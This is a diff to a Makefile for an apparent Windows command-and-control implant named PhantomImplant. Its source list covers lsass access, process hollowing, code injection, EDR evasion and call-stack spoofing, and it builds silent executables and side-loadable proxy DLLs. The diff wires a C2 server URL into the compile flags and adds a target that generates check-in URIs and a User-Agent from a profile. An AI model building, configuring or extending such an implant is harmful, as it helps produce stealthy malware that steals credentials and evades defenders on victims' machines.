@@ -11,6 +11,14 @@ CFLAGS      = -Wall -O2 -Iinclude
 LDFLAGS     = -lntdll -lbcrypt -lwinhttp -lcrypt32 -liphlpapi -lws2_32 -lgdi32 -lshlwapi -ldbghelp
 BUILD_DIR   = build
 
+PROFILE      ?= default
+PROFILE_YAML ?= ../phantom/configs/profiles/$(PROFILE).yaml
+C2_URL       ?=
+
+ifneq ($(C2_URL),)
+CFLAGS += -DC2_SERVER_URL='"$(C2_URL)"'
+endif
+
 SRC         = src/api.c src/syscalls.c src/crypto.c src/injection.c \
               src/hollowing.c src/lsass.c src/transport.c src/msgpack.c src/evasion.c \
               src/edr.c src/callstack.c src/main.c
@@ -19,7 +27,7 @@ ASM_OBJ     = $(BUILD_DIR)/syscalls.obj
 SPOOF_SRC   = asm/spoof.asm
 SPOOF_OBJ   = $(BUILD_DIR)/spoof.obj
 
-.PHONY: all debug release dll clean hashgen gen-hashes help
+.PHONY: all debug release dll profile clean hashgen gen-hashes help
 
 DLL_NAME ?= phantom
 DEF_FILE ?=
@@ -28,9 +36,15 @@ DEF_FILE ?=
 all: debug
 
 # =============================================
+# Profile header (register/checkin URIs + User-Agent)
+# =============================================
+profile:
+	@python3 scripts/gen_profile.py "$(PROFILE_YAML)" include/profile.h
+
+# =============================================
 # Debug build: console output, test harness
 # =============================================
-debug: $(ASM_OBJ) $(SPOOF_OBJ) | $(BUILD_DIR)
+debug: profile $(ASM_OBJ) $(SPOOF_OBJ) | $(BUILD_DIR)
 	@echo "[*] Building PhantomImplant (DEBUG mode)..."
 	$(CC) $(CFLAGS) -DDEBUG_MODE $(SRC) $(ASM_OBJ) $(SPOOF_OBJ) -o $(BUILD_DIR)/phantom-implant-debug.exe $(LDFLAGS)
 	@echo "[+] Debug build: $(BUILD_DIR)/phantom-implant-debug.exe"
@@ -39,7 +53,7 @@ debug: $(ASM_OBJ) $(SPOOF_OBJ) | $(BUILD_DIR)
 # =============================================
 # Release build: silent, no console, stripped
 # =============================================
-release: $(ASM_OBJ) $(SPOOF_OBJ) | $(BUILD_DIR)
+release: profile $(ASM_OBJ) $(SPOOF_OBJ) | $(BUILD_DIR)
 	@echo "[*] Building PhantomImplant (RELEASE mode)..."
 	$(CC) $(CFLAGS) -mwindows $(SRC) $(ASM_OBJ) $(SPOOF_OBJ) -o $(BUILD_DIR)/phantom-implant.exe $(LDFLAGS) -s
 	$(STRIP) $(BUILD_DIR)/phantom-implant.exe 2>/dev/null || true
@@ -49,7 +63,7 @@ release: $(ASM_OBJ) $(SPOOF_OBJ) | $(BUILD_DIR)
 # =============================================
 # DLL build: side-loadable proxy (DllMain entry)
 # =============================================
-dll: $(ASM_OBJ) $(SPOOF_OBJ) | $(BUILD_DIR)
+dll: profile $(ASM_OBJ) $(SPOOF_OBJ) | $(BUILD_DIR)
 	@echo "[*] Building PhantomImplant DLL ($(DLL_NAME).dll)..."
 	$(CC) $(CFLAGS) -DDLL_MODE -shared $(SRC) $(ASM_OBJ) $(SPOOF_OBJ) $(DEF_FILE) -o $(BUILD_DIR)/$(DLL_NAME).dll $(LDFLAGS) -s
 	@ls -lh $(BUILD_DIR)/$(DLL_NAME).dll
